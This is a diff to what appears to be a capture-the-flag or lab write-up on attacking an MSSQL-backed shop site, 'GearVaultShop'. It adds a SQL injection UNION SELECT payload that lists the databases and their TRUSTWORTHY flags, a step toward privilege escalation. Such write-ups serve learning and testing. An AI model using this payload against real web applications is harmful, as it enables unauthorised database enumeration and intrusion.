@@ -269,6 +269,10 @@ The full output is cut off but i can use the source code
 
 ![](Pasted%20image%2020261203190901.png)
 
-This shows me i am `TRUSTWORTHY` on both ``
+This shows me i am `TRUSTWORTHY` on both `GearVaultShop` and `msdb`
+
+```python
+' UNION SELECT '1',(SELECT name+':'+CAST(is_trustworthy_on AS VARCHAR(1))+',' FROM sys.databases FOR XML PATH('')),'3','4','5','6' -- -
+```
 
 
